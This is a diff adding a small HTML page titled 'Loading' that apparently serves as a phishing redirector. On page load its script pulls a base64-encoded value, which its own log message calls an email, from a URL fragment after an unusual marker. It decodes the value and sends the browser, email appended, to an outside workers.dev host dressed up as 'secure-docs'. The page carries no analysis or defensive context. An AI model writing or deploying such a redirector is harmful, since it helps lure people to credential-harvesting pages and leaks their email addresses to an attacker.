@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Loading</title>
+</head>
+<body>
+
+<script>
+(function () {
+  const url = window.location.href;
+
+  function getEncodedValue(u) {
+    // Try to get everything after your main marker
+    const marker = '#?90526790photocxopy=';
+    if (u.includes(marker)) {
+      return u.split(marker)[1];
+    }
+    return null;
+  }
+
+  const encoded = getEncodedValue(url);
+
+  if (!encoded) {
+    console.log("No value found, redirecting without email");
+    window.location.href = "https://secure-docs880842-tgtv.w-q7aetk.workers.dev";
+    return;
+  }
+
+  let decoded = "";
+  try {
+    decoded = atob(encoded);
+  } catch (e) {
+    console.log("Decode failed, using raw value");
+    decoded = encoded;
+  }
+
+  const finalUrl = "https://secure-docs880842-tgtv.w-q7aetk.workers.dev" + encodeURIComponent(decoded);
+
+  window.location.href = finalUrl;
+})();
+</script>
+
+</body>
+</html>
